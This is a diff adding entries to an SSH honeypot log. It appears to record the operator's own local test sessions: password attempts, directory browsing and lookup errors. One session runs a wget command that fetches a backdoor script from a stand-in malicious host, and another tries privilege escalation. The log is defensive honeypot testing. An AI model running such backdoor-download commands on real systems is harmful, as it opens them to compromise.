@@ -12,3 +12,175 @@
 2025-04-18 15:16:00,110 - [COMMAND] 172.19.141.255 ran: ls
 2025-04-18 15:16:03,185 - [COMMAND] 172.19.141.255 ran: uptime
 2025-04-18 15:16:08,233 - [COMMAND] 172.19.141.255 ran: whoami
+2025-09-22 12:16:20,398 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:00:58,855 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:02:14,721 - Connection from 127.0.0.1:53786
+2025-10-02 21:02:15,052 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:02:15,053 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:02:15,054 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:02:15,100 - Auth rejected (none).
+2025-10-02 21:02:24,179 - Login attempt with username: admin and password: admin123
+2025-10-02 21:02:24,180 - Auth granted (password).
+2025-10-02 21:02:29,346 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:02:36,325 - [COMMAND] 127.0.0.1 ran: cd desktop
+2025-10-02 21:02:42,693 - [COMMAND] 127.0.0.1 ran: cd Documentd
+2025-10-02 21:02:54,643 - [COMMAND] 127.0.0.1 ran: cd Documents
+2025-10-02 21:02:56,461 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:02:59,296 - [COMMAND] 127.0.0.1 ran: cd ..
+2025-10-02 21:03:00,766 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:03:05,731 - [COMMAND] 127.0.0.1 ran: exit
+2025-10-02 21:03:05,731 - 127.0.0.1 disconnected (logout).
+2025-10-02 21:03:05,733 - Connection from 127.0.0.1:53786 closed.
+2025-10-02 21:09:39,315 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:11:06,895 - Connection from 127.0.0.1:53680
+2025-10-02 21:11:07,352 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:07,353 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:07,354 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:11:07,391 - Auth rejected (none).
+2025-10-02 21:11:16,730 - Login attempt with username: admin and password: raj
+2025-10-02 21:11:16,730 - Auth rejected (password).
+2025-10-02 21:11:19,738 - Login attempt with username: admin and password: jskj
+2025-10-02 21:11:19,738 - Auth rejected (password).
+2025-10-02 21:11:20,738 - Login attempt with username: admin and password: jskn
+2025-10-02 21:11:20,738 - Auth rejected (password).
+2025-10-02 21:11:20,743 - Socket exception: An existing connection was forcibly closed by the remote host (10054)
+2025-10-02 21:11:20,743 - No channel opened.
+2025-10-02 21:11:20,743 - Connection from 127.0.0.1:53680 closed.
+2025-10-02 21:11:25,894 - Connection from 127.0.0.1:54619
+2025-10-02 21:11:26,279 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:26,280 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:26,281 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:11:26,289 - Auth rejected (none).
+2025-10-02 21:11:29,852 - Login attempt with username: admin and password: 123456
+2025-10-02 21:11:29,853 - Auth rejected (password).
+2025-10-02 21:11:37,950 - Login attempt with username: admin and password: 123456
+2025-10-02 21:11:37,950 - Auth rejected (password).
+2025-10-02 21:11:46,300 - No channel opened.
+2025-10-02 21:11:46,301 - Connection from 127.0.0.1:54619 closed.
+2025-10-02 21:11:59,417 - Connection from 127.0.0.1:54334
+2025-10-02 21:11:59,765 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:59,766 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:11:59,768 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:11:59,779 - Auth rejected (none).
+2025-10-02 21:12:05,438 - Login attempt with username: admin and password: admin123
+2025-10-02 21:12:05,438 - Auth granted (password).
+2025-10-02 21:12:28,777 - [COMMAND] 127.0.0.1 ran: pwd
+2025-10-02 21:12:30,860 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:12:37,277 - [COMMAND] 127.0.0.1 ran: cd Documents
+2025-10-02 21:12:52,425 - [COMMAND] 127.0.0.1 ran: cat mail.txt
+2025-10-02 21:13:03,814 - [COMMAND] 127.0.0.1 ran: ifconfig
+2025-10-02 21:13:09,017 - [COMMAND] 127.0.0.1 ran: whoami
+2025-10-02 21:13:13,718 - [COMMAND] 127.0.0.1 ran: history
+2025-10-02 21:13:39,656 - [COMMAND] 127.0.0.1 ran: uname -a
+2025-10-02 21:13:47,201 - [COMMAND] 127.0.0.1 ran: sudo -l
+2025-10-02 21:13:51,068 - [COMMAND] 127.0.0.1 ran: su admin
+2025-10-02 21:13:54,214 - [SU_ATTEMPT] 127.0.0.1 tried 'su admin' with password: admin123
+2025-10-02 21:14:09,558 - [COMMAND] 127.0.0.1 ran: wget http://malicious-site.com/backdoor.sh
+2025-10-02 21:14:09,559 - [DOWNLOAD_ATTEMPT] 127.0.0.1 tried to download: http://malicious-site.com/backdoor.sh
+2025-10-02 21:14:21,857 - [COMMAND] 127.0.0.1 ran: free -h
+2025-10-02 21:15:15,896 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:15:18,220 - [COMMAND] 127.0.0.1 ran: cd ..
+2025-10-02 21:15:20,221 - Disconnect (code 11): disconnected by user
+2025-10-02 21:15:20,222 - Exception in handle_connection: Client disconnected
+2025-10-02 21:15:20,271 - Connection from 127.0.0.1:54334 closed.
+2025-10-02 21:20:34,516 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:20:52,352 - Connection from 127.0.0.1:61743
+2025-10-02 21:20:52,794 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:20:52,794 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:20:53,783 - [VIRUSTOTAL] 127.0.0.1 - \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:20:53,786 - VirusTotal Analysis: \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:20:53,788 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:20:53,821 - Auth rejected (none).
+2025-10-02 21:21:09,563 - Login attempt with username: admin and password: tadmin123
+2025-10-02 21:21:09,563 - Auth rejected (password).
+2025-10-02 21:21:12,388 - Login attempt with username: admin and password: admin123
+2025-10-02 21:21:12,388 - Auth granted (password).
+2025-10-02 21:21:12,399 - Exception in handle_connection: 'charmap' codec can't encode character '\U0001f7e2' in position 12: character maps to <undefined>
+2025-10-02 21:21:12,406 - Connection from 127.0.0.1:61743 closed.
+2025-10-02 21:21:58,555 - Connection from 127.0.0.1:61575
+2025-10-02 21:21:59,015 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:21:59,016 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:21:59,856 - [VIRUSTOTAL] 127.0.0.1 - \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:21:59,858 - VirusTotal Analysis: \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:21:59,859 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:21:59,883 - Auth rejected (none).
+2025-10-02 21:22:02,635 - Login attempt with username: admin and password: admin123
+2025-10-02 21:22:02,635 - Auth granted (password).
+2025-10-02 21:22:02,641 - Exception in handle_connection: 'charmap' codec can't encode character '\U0001f7e2' in position 12: character maps to <undefined>
+2025-10-02 21:22:02,645 - Connection from 127.0.0.1:61575 closed.
+2025-10-02 21:32:54,414 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:33:11,922 - Connection from 127.0.0.1:49389
+2025-10-02 21:33:12,263 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:33:12,264 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:33:13,267 - [VIRUSTOTAL] 127.0.0.1 - \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:33:13,273 - VirusTotal Analysis: \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:33:13,276 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:33:13,317 - Auth rejected (none).
+2025-10-02 21:33:17,255 - Login attempt with username: admin and password: admin123
+2025-10-02 21:33:17,255 - Auth granted (password).
+2025-10-02 21:33:17,263 - Exception in handle_connection: 'charmap' codec can't encode character '\U0001f7e2' in position 12: character maps to <undefined>
+2025-10-02 21:33:17,267 - Connection from 127.0.0.1:49389 closed.
+2025-10-02 21:38:38,851 - Connection from 127.0.0.1:51118
+2025-10-02 21:38:39,181 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:38:39,182 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:38:39,999 - [VIRUSTOTAL] 127.0.0.1 - \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:38:40,001 - VirusTotal Analysis: \U0001f7e2 CLEAN | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:38:40,004 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:38:40,047 - Auth rejected (none).
+2025-10-02 21:38:43,733 - Login attempt with username: admin and password: admin123
+2025-10-02 21:38:43,733 - Auth granted (password).
+2025-10-02 21:38:43,743 - Exception in handle_connection: 'charmap' codec can't encode character '\U0001f7e2' in position 12: character maps to <undefined>
+2025-10-02 21:38:43,755 - Connection from 127.0.0.1:51118 closed.
+2025-10-02 21:40:38,833 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-02 21:41:19,800 - Connection from 127.0.0.1:61643
+2025-10-02 21:41:20,159 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:41:20,160 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-02 21:41:20,976 - [VIRUSTOTAL] 127.0.0.1 - [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:41:20,979 - VirusTotal Analysis: [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-02 21:41:20,980 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-02 21:41:20,989 - Auth rejected (none).
+2025-10-02 21:41:25,029 - Login attempt with username: admin and password: admin123
+2025-10-02 21:41:25,029 - Auth granted (password).
+2025-10-02 21:41:34,907 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:41:39,741 - [COMMAND] 127.0.0.1 ran: cd Downloads
+2025-10-02 21:41:41,469 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-02 21:41:50,811 - [COMMAND] 127.0.0.1 ran: ./setup.exe
+2025-10-02 21:42:10,801 - [COMMAND] 127.0.0.1 ran: exit
+2025-10-02 21:42:10,801 - 127.0.0.1 disconnected (logout).
+2025-10-02 21:42:10,802 - Connection from 127.0.0.1:61643 closed.
+2025-10-13 21:45:49,228 - SSH Honeypot started on 0.0.0.0:2222
+2025-10-13 21:46:35,132 - Connection from 127.0.0.1:55354
+2025-10-13 21:46:35,536 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-13 21:46:35,537 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2025-10-13 21:46:36,474 - [VIRUSTOTAL] 127.0.0.1 - [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-13 21:46:36,477 - VirusTotal Analysis: [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2025-10-13 21:46:36,478 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2025-10-13 21:46:36,524 - Auth rejected (none).
+2025-10-13 21:46:43,818 - Login attempt with username: admin and password: admin123
+2025-10-13 21:46:43,819 - Auth granted (password).
+2025-10-13 21:46:46,502 - [COMMAND] 127.0.0.1 ran: cls
+2025-10-13 21:46:49,521 - [COMMAND] 127.0.0.1 ran: ls
+2025-10-13 21:46:52,769 - [COMMAND] 127.0.0.1 ran: exit
+2025-10-13 21:46:52,769 - 127.0.0.1 disconnected (logout).
+2025-10-13 21:46:52,770 - Connection from 127.0.0.1:55354 closed.
+2026-02-13 10:35:35,673 - SSH Honeypot started on 0.0.0.0:2222
+2026-02-13 10:35:56,647 - Connection from 127.0.0.1:63236
+2026-02-13 10:35:56,937 - [GEOLOCATION] 127.0.0.1 - Unknown, Unknown, Unknown | ISP: Unknown
+2026-02-13 10:35:56,938 - Attacker Geolocation: Unknown, Unknown, Unknown | ISP: Unknown
+2026-02-13 10:35:58,138 - [VIRUSTOTAL] 127.0.0.1 - [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2026-02-13 10:35:58,139 - VirusTotal Analysis: [CLEAN] | Malicious: 0, Suspicious: 0 | ASN: Unknown (Unknown) | Country: Unknown
+2026-02-13 10:35:58,140 - Connected (version 2.0, client OpenSSH_for_Windows_9.5)
+2026-02-13 10:35:58,195 - Auth rejected (none).
+2026-02-13 10:36:03,473 - Login attempt with username: admin and password: admin
+2026-02-13 10:36:03,473 - Auth rejected (password).
+2026-02-13 10:36:05,856 - Login attempt with username: admin and password: admin
+2026-02-13 10:36:05,856 - Auth rejected (password).
+2026-02-13 10:36:14,812 - Login attempt with username: admin and password: admin123
+2026-02-13 10:36:14,813 - Auth granted (password).
+2026-02-13 10:36:26,621 - [COMMAND] 127.0.0.1 ran: ls
+2026-02-13 10:36:30,564 - [COMMAND] 127.0.0.1 ran: cd Pictures
+2026-02-13 10:36:32,227 - [COMMAND] 127.0.0.1 ran: ls
+2026-02-13 10:36:37,095 - [COMMAND] 127.0.0.1 ran: cd Vacations
+2026-02-13 10:36:45,489 - [COMMAND] 127.0.0.1 ran: exit
+2026-02-13 10:36:45,489 - 127.0.0.1 disconnected (logout).
+2026-02-13 10:36:45,494 - Connection from 127.0.0.1:63236 closed.
